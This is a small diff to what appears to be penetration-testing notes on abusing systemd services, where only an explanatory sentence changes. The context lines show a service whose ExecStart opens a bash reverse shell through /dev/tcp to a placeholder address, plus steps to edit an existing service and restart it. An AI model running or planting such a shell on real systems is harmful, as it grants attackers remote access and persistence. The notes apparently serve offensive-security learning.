@@ -32,7 +32,7 @@ ExecStart=/bin/bash -c '/bin/bash -i >& /dev/tcp/<ip>/<port> 0>&1'
 [Install]
 WantedBy=multi-user.target
 ```
-If we are only able to edit an existing service, modify service type and ExecStart then we are good to go, remember we need:
+If we are only able to edit an existing service, modify service type and ExecStart then we are good to go, remember we need to use the following to trigger after edit:
 ```
 systemctl daemon-reload
 systemctl restart <service_name>
